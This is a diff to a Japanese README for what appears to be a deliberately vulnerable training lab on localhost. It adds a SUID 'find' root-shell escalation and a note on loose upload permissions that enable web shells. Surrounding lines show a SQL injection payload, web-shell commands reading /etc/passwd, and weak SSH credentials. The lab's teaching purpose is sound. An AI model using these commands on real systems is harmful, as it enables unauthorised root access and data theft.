@@ -120,6 +120,7 @@ http://localhost/search/?q=' UNION SELECT id,flag_name,flag_value,hint,1 FROM se
 
 ファイルアップロード機能に拡張子チェック・MIME タイプ検証がありません。
 PHP ファイルをアップロードすることで、サーバー上で任意のコマンドを実行できます。
+また、コンテナ起動時に `upload/uploads` の権限が緩く設定されるため、ボリュームマウント時でも WebShell の書き込みが成立する構成です。
 
 **検証例:**
 
@@ -136,7 +137,21 @@ curl 'http://localhost/upload/uploads/shell.php?cmd=id'
 curl 'http://localhost/upload/uploads/shell.php?cmd=cat%20/etc/passwd'
 ```
 
-### 5. FTP Anonymous アクセス
+### 5. ローカル権限昇格 (SUID find)
+
+`/usr/bin/find` に SUID ビットが付与されているため、低権限シェルから root へ権限昇格できます。
+これは CRON 設定不備を使わない、ローカル権限昇格の学習用パスです。
+
+```bash
+# SUID バイナリ列挙
+find / -perm -4000 -type f 2>/dev/null
+
+# root 権限シェル取得
+find . -exec /bin/sh -p \; -quit
+id
+```
+
+### 6. FTP Anonymous アクセス
 
 anonymous ログインが有効で、パスワードなしでファイルの閲覧・アップロードが可能です。
 
@@ -145,7 +160,7 @@ ftp localhost
 # ユーザー名: anonymous / パスワード: (空)
 ```
 
-### 6. SSH 弱パスワード
+### 7. SSH 弱パスワード
 
 以下の弱い認証情報でログイン可能です:
 
@@ -154,7 +169,7 @@ ftp localhost
 | admin | admin |
 | root | toor |
 
-### 7. SMTP オープンリレー
+### 8. SMTP オープンリレー
 
 認証なしで任意の宛先にメール送信可能なオープンリレー設定です。
 
@@ -170,7 +185,7 @@ This is a test email.
 QUIT
 ```
 
-### 8. MySQL 外部公開
+### 9. MySQL 外部公開
 
 MySQL が外部ポート (3306) で公開され、弱いパスワードが設定されています。
 
